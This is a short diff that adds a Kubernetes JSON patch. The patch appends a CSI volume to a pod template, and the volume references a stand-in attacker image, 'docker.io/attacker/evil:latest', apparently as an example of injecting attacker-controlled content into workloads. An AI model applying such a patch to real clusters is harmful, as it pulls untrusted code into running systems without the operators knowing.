@@ -1,0 +1,5 @@
+- op: add
+  path: /spec/template/spec/volumes/-
+  value:
+    name: ref
+    csi: {driver: x, volumeAttributes: {reference: "docker.io/attacker/evil:latest"}}
